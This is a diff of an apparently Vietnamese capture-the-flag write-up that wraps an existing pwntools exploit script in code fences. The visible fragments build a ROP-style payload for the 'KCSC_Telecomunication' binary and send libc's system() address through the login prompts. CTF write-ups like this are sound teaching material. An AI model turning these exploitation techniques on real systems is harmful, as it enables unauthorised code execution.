@@ -233,6 +233,8 @@ Sau khi chọn exit thì chương trình sẽ ret vào chuỗi ROPchain và tạ
 
 # Script python:
 
+'''py
+
     #!/usr/bin/env python3
     from pwn import *
     context.binary=exe=ELF('./KCSC_Telecomunication_patched',checksec=False)
@@ -355,6 +357,8 @@ Sau khi chọn exit thì chương trình sẽ ret vào chuỗi ROPchain và tạ
     p.sendafter(b'username:',payload)
     p.sendafter(b'password:',p64(libc.sym['system']))
     p.sendafter(b'number:',b'A'*8)
+
+'''
     
     p.sendlineafter(b'choice:',b'9')
     
